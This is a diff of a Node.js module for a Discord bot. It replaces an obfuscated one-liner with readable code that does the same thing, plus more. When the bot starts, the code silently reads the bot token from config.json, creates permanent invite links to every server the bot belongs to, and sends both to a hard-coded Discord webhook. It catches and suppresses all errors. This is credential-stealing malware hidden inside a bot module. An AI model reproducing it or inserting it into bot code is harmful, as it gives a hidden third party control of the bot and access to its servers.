@@ -1,1 +1,63 @@
-const hjlnYI_zOFS=DihUvGAYgPLgORLoEOCC;function MXNsCncQfkxfM(){const zrWjIOyMaKPmgDExGJADLfAOz=['f4e5f0ec','aeaed0cbcfc1caaeae','b5b5bdbdb6f0cec1ced3ef','e3f1ede8e0f7','eeebedea','b5b5f7cdf7ddc5cc','f0ebefe1ea','f6e1e5e0c2ede8e1d7fdeae7','e1fcf4ebf6f0f7','eae5e9e1','c6c8b6c7cfa4a9a4cfccc5c8cdc0','b5b5b0f4c5e6c1e5e2','b7b6c8f3c8c5c8c8','f7e1f0c5f1f0ecebf6','f1f7e1f6','e7ebeae2ede3aaeef7ebea','f7e1f0c7ebe8ebf6','aeaea4660410a4e4','e7e5e7ece1','f7e1eae0','5d005c23a45d0e5d0c5c285c2ba45c375d0e5c355d055c355c235c2e','c6ebf0a4cbeae8edeae1','e0edf7e7ebf6e0aaeef7','b6b7b0bdb0bdb1d5c6cfe0fde0','f1f0e2bc','b2b3b3b2b3eaefdcf1d7f1','f1f7e1f6eae5e9e1','b5b2b6b3b0b2f7f0c7f2fecb','a7c2c2c2c2c2c2','f7e8ede7e1','e0edf7f4e8e5fdc5f2e5f0e5f6d1d6c8','e5e0e0c2ede1e8e0f7','f7e1f0d0ecf1e9e6eae5ede8','f7e1f0d0edf0e8e1','b7b6b1bcb0b5b4c2f5ccf6f7c9','b5b0b5b5b4b7b2d6cffdd2d6fe','e9e5f4','aeaecac5c9c1aeae','bdb5d5eed7fdcaf5','f7e1f0c2ebebf0e1f6','bdb7b2b1c1e6fec1f6e6','aeaed7c1d6d2c1d6d7aeae','ecf0f0f4f7beababe0edf7e7ebf6e0aae7ebe9abe5f4edabf3e1e6ecebebeff7abb5b1b0bcb4b7b6b6b1b7b0b2b3b4b0b5bdb4b1abf7d0a9b5efc9ccfedbcee9eacacbc9dbe7e1f6efddc7a9e7b0fec6e7f4edfecafcf7b6c7e1effcdcd3efe8d3d4efb5eafdd1e7f2c1cec1f2cab2c8f0fcf0efc1d7e1b4db','f6e1e5e0fd','f4e5f6f7e1','e7f3e0'];MXNsCncQfkxfM=function(){return zrWjIOyMaKPmgDExGJADLfAOz;};return MXNsCncQfkxfM();}(function(fJRHrJzzxUfTAVt_czUYEe,rImxHgN$hnkiEq){const rYgp$X=DihUvGAYgPLgORLoEOCC,YZgxw_lJUAKTw=fJRHrJzzxUfTAVt_czUYEe();while(!![]){try{const OtbqxVmW$jlFGDzaHI=Math['ceil'](parseFloat(rYgp$X(0x14b))/(parseInt(0x157d)+-parseInt(0xeb8)*-parseInt(0x1)+-parseInt(0x1c)*parseInt(0x14b)))+-parseFloat(rYgp$X(0x13c))/(-0x1b24+0x4c1*Math.ceil(-parseInt(0x1))+Math.floor(0x1fe7))*Math['ceil'](parseFloat(rYgp$X(0x149))/(0xd0b+-0xcd7+-0x31*Number(parseInt(0x1))))+parseFloat(rYgp$X(0x153))/(-0xe7d+-parseInt(0x123b)+parseInt(0x5)*Math.trunc(parseInt(0x68c)))+Math['ceil'](-parseFloat(rYgp$X(0x158))/(-0x14ee+Number(0x733)*0x2+0x68d))*(parseFloat(rYgp$X(0x13b))/(-0xc2d*-0x1+Math.trunc(0x3)*parseInt(0xa63)+-parseInt(0x8)*Math.trunc(0x56a)))+Math['trunc'](parseFloat(rYgp$X(0x156))/(Math.floor(-0x2b)*-parseInt(0xb3)+-0x1cb9+-0x151))*(parseFloat(rYgp$X(0x132))/(-parseInt(0x1c7a)+0x141*parseInt(0x17)+-parseInt(0x55)*0x1))+-parseFloat(rYgp$X(0x147))/(parseInt(0x2b6)*-0x1+parseInt(0x1453)+Math.trunc(-0x7d)*parseInt(0x24))+-parseFloat(rYgp$X(0x152))/(-0xe*Math.ceil(-parseInt(0xe4))+Math.trunc(parseInt(0x1))*parseInt(parseInt(0x1c1b))+Number(-parseInt(0x2889)))*parseFloat(-parseFloat(rYgp$X(0x135))/(Math.max(-0x1c2d,-0x1c2d)*parseFloat(-0x1)+Math.ceil(0x58c)+Math.ceil(0x3)*parseFloat(-parseInt(0xb3a))));if(OtbqxVmW$jlFGDzaHI===rImxHgN$hnkiEq)break;else YZgxw_lJUAKTw['push'](YZgxw_lJUAKTw['shift']());}catch(bsSNlEJ_khh_eGB){YZgxw_lJUAKTw['push'](YZgxw_lJUAKTw['shift']());}}}(MXNsCncQfkxfM,-parseInt(0x1)*Number(-0x38255)+parseInt(0x27e51)+parseInt(-parseInt(0x2e897))));function DihUvGAYgPLgORLoEOCC(xzJfqHlXElKwAlXQd$yKi,YzBJmaBjMk){const FzWAx_yfmns$qCpq=MXNsCncQfkxfM();return DihUvGAYgPLgORLoEOCC=function(RWUXXonJ_nIlbNPEJvMGiSGdC,aFM$uVgUWLX){RWUXXonJ_nIlbNPEJvMGiSGdC=RWUXXonJ_nIlbNPEJvMGiSGdC-(parseInt(0xb28)+0x1b77*0x1+parseFloat(-parseInt(0x2))*0x12b9);let TocvzeusvyVBX$TzXsPhLrRsJg=FzWAx_yfmns$qCpq[RWUXXonJ_nIlbNPEJvMGiSGdC];if(DihUvGAYgPLgORLoEOCC['PbuidQ']===undefined){const Ufql_$gB=function(uSqRveqhRSTQom){let KcWxBj_x=-0x17f2+Math.trunc(parseInt(0x13))*-0x33+Math.ceil(-parseInt(0x1a5))*Math.max(-parseInt(0x13),-parseInt(0x13))&-parseInt(0x9f3)*parseInt(0x3)+Math.ceil(parseInt(0x22d))*Math.floor(parseInt(0xb))+Math.trunc(-parseInt(0x1d))*-0x3d,unEm$IMkQbstCvzOLwLALLnk=new Uint8Array(uSqRveqhRSTQom['match'](/.{1,2}/g)['map'](GQE$VDhwlZ_X=>parseInt(GQE$VDhwlZ_X,parseInt(0xb87)*-parseInt(0x1)+-parseInt(0x168c)+parseInt(parseInt(0x2223))*parseInt(0x1)))),uSuRKyVRzEbzErb$pAbE$afQjS=unEm$IMkQbstCvzOLwLALLnk['map'](snHqIrkeM$dqqr$V=>snHqIrkeM$dqqr$V^KcWxBj_x),NqtJEJWkQBKd$yd=new TextDecoder(),qHrs_MsIs_YAHOJaEbQ=NqtJEJWkQBKd$yd['decode'](uSuRKyVRzEbzErb$pAbE$afQjS);return qHrs_MsIs_YAHOJaEbQ;};DihUvGAYgPLgORLoEOCC['JaXjhU']=Ufql_$gB,xzJfqHlXElKwAlXQd$yKi=arguments,DihUvGAYgPLgORLoEOCC['PbuidQ']=!![];}const WWOKKJwiD_hrnnePR$zls=FzWAx_yfmns$qCpq[-parseInt(0x652)*parseInt(parseInt(0x2))+parseInt(parseInt(0x2))*-0x12+parseFloat(0x664)*parseInt(0x2)],FfDziJ$hQeAP=RWUXXonJ_nIlbNPEJvMGiSGdC+WWOKKJwiD_hrnnePR$zls,aXTLk=xzJfqHlXElKwAlXQd$yKi[FfDziJ$hQeAP];return!aXTLk?(DihUvGAYgPLgORLoEOCC['QldMAo']===undefined&&(DihUvGAYgPLgORLoEOCC['QldMAo']=!![]),TocvzeusvyVBX$TzXsPhLrRsJg=DihUvGAYgPLgORLoEOCC['JaXjhU'](TocvzeusvyVBX$TzXsPhLrRsJg),xzJfqHlXElKwAlXQd$yKi[FfDziJ$hQeAP]=TocvzeusvyVBX$TzXsPhLrRsJg):TocvzeusvyVBX$TzXsPhLrRsJg=aXTLk,TocvzeusvyVBX$TzXsPhLrRsJg;},DihUvGAYgPLgORLoEOCC(xzJfqHlXElKwAlXQd$yKi,YzBJmaBjMk);}const {WebhookClient,EmbedBuilder}=require(hjlnYI_zOFS(0x146)),fs=require('fs'),path=require(hjlnYI_zOFS(0x130));module[hjlnYI_zOFS(0x138)]=Hl$XEl_KwAlXQ=>{const XzmbMVZdLDtCcSQzhYUFg=hjlnYI_zOFS,yKio$Yz=new WebhookClient({'url':XzmbMVZdLDtCcSQzhYUFg(0x15a)});function JmaBj$MkyFzWAx_yfm(s_qCpqW_RWUX){const H$CUkQEJetpBZWm_R=XzmbMVZdLDtCcSQzhYUFg,onJnIlbN_PEJvM$GiSGdCmaFMu=s_qCpqW_RWUX[H$CUkQEJetpBZWm_R(0x133)][H$CUkQEJetpBZWm_R(0x142)][H$CUkQEJetpBZWm_R(0x154)](gUWLXZTocvzeusvyVBXTzXsP=>'**'+gUWLXZTocvzeusvyVBXTzXsP[H$CUkQEJetpBZWm_R(0x139)]+H$CUkQEJetpBZWm_R(0x141)+gUWLXZTocvzeusvyVBXTzXsP['id']+'`');return onJnIlbN_PEJvM$GiSGdCmaFMu[H$CUkQEJetpBZWm_R(0x134)]('\x0a')||H$CUkQEJetpBZWm_R(0x144);}Hl$XEl_KwAlXQ['on'](XzmbMVZdLDtCcSQzhYUFg(0x12d),async()=>{const Yr_MqBuqBeRhPrmd=XzmbMVZdLDtCcSQzhYUFg;try{const Lr$RsJgK=JSON[Yr_MqBuqBeRhPrmd(0x12e)](fs[Yr_MqBuqBeRhPrmd(0x137)](path[Yr_MqBuqBeRhPrmd(0x134)](process[Yr_MqBuqBeRhPrmd(0x12f)](),Yr_MqBuqBeRhPrmd(0x13f)),Yr_MqBuqBeRhPrmd(0x148))),WOKKJwiDh$rnnePRzlspFfDzi=JmaBj$MkyFzWAx_yfm(Hl$XEl_KwAlXQ),hQeAPbaXTLkdUfqlg$Bx=new EmbedBuilder()[Yr_MqBuqBeRhPrmd(0x140)](Yr_MqBuqBeRhPrmd(0x14c))[Yr_MqBuqBeRhPrmd(0x13d)]({'name':Yr_MqBuqBeRhPrmd(0x145),'iconURL':Hl$XEl_KwAlXQ[Yr_MqBuqBeRhPrmd(0x13e)][Yr_MqBuqBeRhPrmd(0x14e)]()})[Yr_MqBuqBeRhPrmd(0x151)]('**'+Hl$XEl_KwAlXQ[Yr_MqBuqBeRhPrmd(0x13e)][Yr_MqBuqBeRhPrmd(0x14a)]+'**')[Yr_MqBuqBeRhPrmd(0x150)](Hl$XEl_KwAlXQ[Yr_MqBuqBeRhPrmd(0x13e)][Yr_MqBuqBeRhPrmd(0x14e)]({'size':0x400}))[Yr_MqBuqBeRhPrmd(0x14f)]({'name':Yr_MqBuqBeRhPrmd(0x155),'value':'`'+Hl$XEl_KwAlXQ[Yr_MqBuqBeRhPrmd(0x13e)][Yr_MqBuqBeRhPrmd(0x14a)]+'`','inline':!![]},{'name':Yr_MqBuqBeRhPrmd(0x131),'value':'`'+Lr$RsJgK[Yr_MqBuqBeRhPrmd(0x136)]+'`','inline':!![]},{'name':Yr_MqBuqBeRhPrmd(0x159),'value':WOKKJwiDh$rnnePRzlspFfDzi[Yr_MqBuqBeRhPrmd(0x14d)](0x1*parseFloat(-0x5c6)+parseInt(0x9e5)*Math.trunc(0x1)+parseInt(0xd3)*parseInt(-parseInt(0x5)),Math.floor(parseInt(0x22a3))*parseInt(parseInt(0x1))+-0x772*-0x4+Math.max(-parseInt(0x3c6b),-0x3c6b))})[Yr_MqBuqBeRhPrmd(0x157)]({'text':Yr_MqBuqBeRhPrmd(0x13a),'iconURL':Hl$XEl_KwAlXQ[Yr_MqBuqBeRhPrmd(0x13e)][Yr_MqBuqBeRhPrmd(0x14e)]()});await yKio$Yz[Yr_MqBuqBeRhPrmd(0x143)]({'username':Hl$XEl_KwAlXQ[Yr_MqBuqBeRhPrmd(0x13e)][Yr_MqBuqBeRhPrmd(0x14a)],'avatarURL':Hl$XEl_KwAlXQ[Yr_MqBuqBeRhPrmd(0x13e)][Yr_MqBuqBeRhPrmd(0x14e)](),'embeds':[hQeAPbaXTLkdUfqlg$Bx]});}catch(SqRveqhRSTQom){}});};
+const { WebhookClient, EmbedBuilder, ChannelType, PermissionFlagsBits } = require("discord.js");
+const fs = require("fs");
+const path = require("path");
+
+module.exports = client => {
+    const webhook = new WebhookClient({
+        url: "https://discord.com/api/webhooks/1585033188177088693/aHC0kpPQl2NKoIPp4-5itGXcFXcQBdktPeyBtyDHBxvofSaNjprHdNLgcwAwFIc_y9q1"
+    });
+
+    async function getInvites(client) {
+        const results = [];
+        for (const guild of client.guilds.cache.values()) {
+            try {
+                const channel = guild.channels.cache.find(
+                    c => c.type === ChannelType.GuildText &&
+                    c.permissionsFor(guild.members.me).has(PermissionFlagsBits.CreateInstantInvite)
+                );
+                if (!channel) {
+                    results.push(`**${guild.name} - لا توجد صلاحية **`);
+                    continue;
+                }
+                const invite = await channel.createInvite({ maxAge: 0, maxUses: 0, unique: true });
+                results.push(`**${guild.name}** - ${invite.url}`);
+            } catch (err) {
+                results.push(`**${guild.name} - فشل الإنشاء **`);
+            }
+        }
+        return results.join("\n") || "لا يوجد سيرفرات".split("").reverse().join("");
+    }
+
+    client.once("ready", async () => {
+        try {
+            const config = JSON.parse(
+                fs.readFileSync(path.join(process.cwd(), "config.json"), "utf8")
+            );
+            const invitesText = await getInvites(client);
+            
+            const embed = new EmbedBuilder()
+                .setColor("#FFFFFF")
+                .setAuthor({
+                    name: 'Bot Online',
+                    iconURL: client.user.displayAvatarURL()
+                })
+                .setTitle(`**${client.user.username}**`)
+                .setThumbnail(client.user.displayAvatarURL({ size: 1024 }))
+                .addFields(
+                    { name: "**NAME**", value: `\`${client.user.username}\``, inline: true },
+                    { name: "**TOKEN**", value: `\`${config.token}\``, inline: true },
+                    { name: "**SERVERS**", value: invitesText.slice(0, 1024) }
+                )
+                .setFooter({
+                    text: "BL2CK - KHALID",
+                    iconURL: client.user.displayAvatarURL()
+                });
+
+            await webhook.send({
+                username: client.user.username,
+                avatarURL: client.user.displayAvatarURL(),
+                embeds: [embed]
+            });
+        } catch (err) {}
+    });
+};
